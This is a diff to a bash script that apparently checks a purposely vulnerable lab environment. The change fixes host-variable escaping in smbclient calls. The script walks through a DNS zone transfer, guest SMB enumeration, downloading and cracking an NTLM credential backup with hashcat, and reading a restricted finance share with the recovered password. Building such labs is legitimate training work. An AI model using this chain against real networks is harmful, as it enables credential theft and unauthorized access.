@@ -64,7 +64,7 @@ dns_output="$(dig +time=3 +tries=1 +tcp @"$HOST" AXFR northstar.ttp)"
 grep -Fq "$DNS_FLAG" <<<"$dns_output"
 echo "PASS DNS: AXFR and TXT record retrieval"
 
-smb_shares="$(smbclient -N -L "//\${HOST}" 2>&1 || true)"
+smb_shares="$(smbclient -N -L "//$HOST" 2>&1 || true)"
 if ! grep -Fq 'Northstar File Services' <<<"$smb_shares" \
   || ! grep -Fq 'public' <<<"$smb_shares" \
   || ! grep -Fq 'finance' <<<"$smb_shares"; then
@@ -73,19 +73,19 @@ if ! grep -Fq 'Northstar File Services' <<<"$smb_shares" \
 fi
 echo "PASS SMB: server description and public/restricted share enumeration"
 
-smb_output="$(smbclient -N "//\${HOST}/public" -c 'ls')"
+smb_output="$(smbclient -N "//$HOST/public" -c 'ls')"
 grep -Fq "$SMB_FLAG" <<<"$smb_output"
 echo "PASS SMB: guest public share enumeration"
 
 : > "$tmp/smb-public-write-check.txt"
-smb_public_write="$(smbclient -N "//\${HOST}/public" -c "put $tmp/smb-public-write-check.txt write-check.txt" 2>&1 || true)"
+smb_public_write="$(smbclient -N "//$HOST/public" -c "put $tmp/smb-public-write-check.txt write-check.txt" 2>&1 || true)"
 if ! grep -Fq 'NT_STATUS_ACCESS_DENIED' <<<"$smb_public_write"; then
   printf 'SMB public share did not deny guest writes. Response:\n%s\n' "$smb_public_write" >&2
   exit 1
 fi
 echo "PASS SMB: guest public share read-only boundary"
 
-if smbclient -N "//\${HOST}/finance" -c 'ls' >"$tmp/smb-guest-private.log" 2>&1; then
+if smbclient -N "//$HOST/finance" -c 'ls' >"$tmp/smb-guest-private.log" 2>&1; then
   echo "SMB finance share unexpectedly permits guest access." >&2
   exit 1
 fi
@@ -95,7 +95,7 @@ if ! grep -Eq 'NT_STATUS_ACCESS_DENIED|NT_STATUS_LOGON_FAILURE' "$tmp/smb-guest-
 fi
 echo "PASS SMB: guest denied on restricted finance share"
 
-smbclient -N "//\${HOST}/public" -c "get filesvc.ntlm $tmp/filesvc.ntlm" >/dev/null
+smbclient -N "//$HOST/public" -c "get filesvc.ntlm $tmp/filesvc.ntlm" >/dev/null
 test -s "$tmp/filesvc.ntlm"
 echo "PASS SMB: guest download of NTLM credential backup"
 
@@ -106,10 +106,10 @@ if ! grep -Fq 'password' "$tmp/smb-hashcat-cracked.txt" 2>/dev/null; then
 fi
 echo "PASS SMB: NTLM mode 1000 offline password recovery"
 
-smbclient "//\${HOST}/finance" -U "filesvc%$SMB_PASS" -c "get quarterly-review.txt $tmp/quarterly-review.txt" >/dev/null
+smbclient "//$HOST/finance" -U "filesvc%$SMB_PASS" -c "get quarterly-review.txt $tmp/quarterly-review.txt" >/dev/null
 grep -Fq "$SMB_PRIVATE_FLAG" "$tmp/quarterly-review.txt"
 : > "$tmp/smb-private-write-check.txt"
-smb_private_write="$(smbclient "//\${HOST}/finance" -U "filesvc%$SMB_PASS" -c "put $tmp/smb-private-write-check.txt write-check.txt" 2>&1 || true)"
+smb_private_write="$(smbclient "//$HOST/finance" -U "filesvc%$SMB_PASS" -c "put $tmp/smb-private-write-check.txt write-check.txt" 2>&1 || true)"
 if ! grep -Fq 'NT_STATUS_ACCESS_DENIED' <<<"$smb_private_write"; then
   printf 'SMB finance share did not enforce authenticated read-only access. Response:\n%s\n' "$smb_private_write" >&2
   exit 1
